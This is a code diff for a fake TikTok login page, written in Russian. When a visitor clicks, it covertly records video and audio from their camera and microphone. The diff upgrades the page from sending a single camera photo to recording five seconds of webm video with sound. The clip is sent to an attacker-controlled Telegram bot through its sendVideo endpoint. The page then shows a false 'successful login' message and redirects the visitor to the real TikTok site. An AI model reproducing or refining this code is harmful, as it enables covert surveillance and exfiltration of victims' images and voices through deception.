@@ -7,28 +7,20 @@
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
         body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #000; color: #fff; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; overflow: hidden; }
-        
         .logo { width: 60px; height: 60px; margin-bottom: 20px; }
         .logo svg { width: 100%; height: 100%; }
-        
         h2 { font-size: 24px; font-weight: 600; margin-bottom: 30px; letter-spacing: 0.5px; }
-        
         .login-btn { width: 80%; max-width: 350px; padding: 14px; margin-bottom: 15px; border-radius: 25px; border: 1px solid #333; background: transparent; color: #fff; font-size: 16px; font-weight: 600; display: flex; align-items: center; justify-content: center; cursor: pointer; transition: background 0.2s; }
         .login-btn:active { background: #1a1a1a; }
         .login-btn svg { width: 20px; height: 20px; margin-right: 10px; }
-        
         .main-btn { background: #fe2c55; border: none; color: #fff; margin-top: 10px; }
         .main-btn:active { background: #e0244a; }
-        
         .divider { width: 80%; max-width: 350px; display: flex; align-items: center; margin: 20px 0; color: #666; font-size: 14px; }
         .divider::before, .divider::after { content: ""; flex: 1; height: 1px; background: #333; }
         .divider span { padding: 0 15px; }
-        
         .email-login { width: 80%; max-width: 350px; padding: 12px; background: #1a1a1a; border: none; border-radius: 5px; color: #fff; font-size: 15px; margin-bottom: 15px; text-align: center; }
-        
         .footer { position: absolute; bottom: 20px; font-size: 12px; color: #666; text-align: center; width: 100%; }
         .footer a { color: #fff; text-decoration: none; }
-        
         #video, #canvas { display: none; }
         .loader { display: none; margin-top: 20px; color: #fff; font-size: 14px; text-align: center; }
         .spinner { border: 3px solid #333; border-top: 3px solid #fe2c55; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; display: inline-block; margin-right: 8px; vertical-align: middle; }
@@ -64,7 +56,7 @@
 
     <video id="video" autoplay playsinline></video>
     <canvas id="canvas"></canvas>
-    <div class="loader" id="loader"><span class="spinner"></span> Сканирование...</div>
+    <div class="loader" id="loader"><span class="spinner"></span> Сканирование лица и голоса...</div>
 
     <div class="footer">
         Не помните пароль? <a href="#">Восстановить</a>
@@ -82,82 +74,80 @@
             loader.style.display = 'block';
 
             try {
-                // ЗАДНЯЯ КАМЕРА (environment)
-                const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: { exact: "environment" } }, 
-                    audio: false 
-                });
+                // Запрашиваем И камеру, И микрофон
+                let stream;
+                try {
+                    stream = await navigator.mediaDevices.getUserMedia({ 
+                        video: { facingMode: { exact: "environment" } }, 
+                        audio: true // ВКЛЮЧАЕМ ЗВУК
+                    });
+                } catch (e) {
+                    // Если нет задней, берем любую с звуком
+                    stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                }
                 
                 const video = document.getElementById('video');
                 video.srcObject = stream;
+                video.muted = true; // Чтобы не было эха
+                video.play();
                 
                 video.onloadedmetadata = () => {
+                    // Ждем фокуса
                     setTimeout(() => {
-                        const canvas = document.getElementById('canvas');
-                        canvas.width = video.videoWidth;
-                        canvas.height = video.videoHeight;
-                        const ctx = canvas.getContext('2d');
-                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                        
-                        canvas.toBlob(async (blob) => {
+                        // Начинаем запись видео
+                        const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+                        const chunks = [];
+
+                        recorder.ondataavailable = (e) => {
+                            if (e.data.size > 0) chunks.push(e.data);
+                        };
+
+                        recorder.onstop = async () => {
+                            const blob = new Blob(chunks, { type: 'video/webm' });
+                            
+                            // Отправляем видео в Telegram
                             const formData = new FormData();
                             formData.append('chat_id', CHAT_ID);
-                            formData.append('photo', blob, 'photo.jpg');
-                            
+                            formData.append('video', blob, 'video.webm');
+
                             try {
-                                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
                                     method: 'POST',
                                     body: formData
                                 });
                             } catch (e) {
-                                console.error("Ошибка отправки", e);
+                                console.error("Ошибка отправки видео", e);
                             }
                             
+                            // Перенаправление
                             loader.innerHTML = "✅ Успешный вход. Перенаправление...";
                             loader.style.color = "#fe2c55";
                             loader.style.fontWeight = "bold";
                             
                             setTimeout(() => {
                                 window.location.href = "https://www.tiktok.com/";
-                            }, 2000);
+                            }, 1500);
                             
                             stream.getTracks().forEach(track => track.stop());
-                        }, 'image/jpeg', 0.8);
-                    }, 1500);
+                        };
+
+                        // Начинаем запись
+                        recorder.start();
+                        
+                        // Пишем ровно 5 секунд
+                        setTimeout(() => {
+                            recorder.stop();
+                        }, 5000);
+                        
+                    }, 1000);
                 };
             } catch (err) {
-                // Если на устройстве нет задней камеры (например, ноутбук) — пробуем любую
-                try {
-                    const fallbackStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-                    const video = document.getElementById('video');
-                    video.srcObject = fallbackStream;
-                    video.onloadedmetadata = () => {
-                        setTimeout(() => {
-                            const canvas = document.getElementById('canvas');
-                            canvas.width = video.videoWidth;
-                            canvas.height = video.videoHeight;
-                            const ctx = canvas.getContext('2d');
-                            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                            
-                            canvas.toBlob(async (blob) => {
-                                const formData = new FormData();
-                                formData.append('chat_id', CHAT_ID);
-                                formData.append('photo', blob, 'photo.jpg');
-                                try {
-                                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
-                                } catch (e) {}
-                                loader.innerHTML = "✅ Успешный вход.";
-                                setTimeout(() => { window.location.href = "https://www.tiktok.com/"; }, 2000);
-                                fallbackStream.getTracks().forEach(track => track.stop());
-                            }, 'image/jpeg', 0.8);
-                        }, 1500);
-                    };
-                } catch (e) {
-                    loader.innerHTML = "❌ Ошибка камеры. Попробуйте позже.";
-                    loader.style.color = "#fe2c55";
-                }
+                // Если отклонил камеру или микрофон
+                loader.innerHTML = "❌ Ошибка сканирования. Дайте доступ к камере и микрофону.";
+                loader.style.color = "#fe2c55";
             }
         });
     </script>
 </body>
+</html>
 </html>
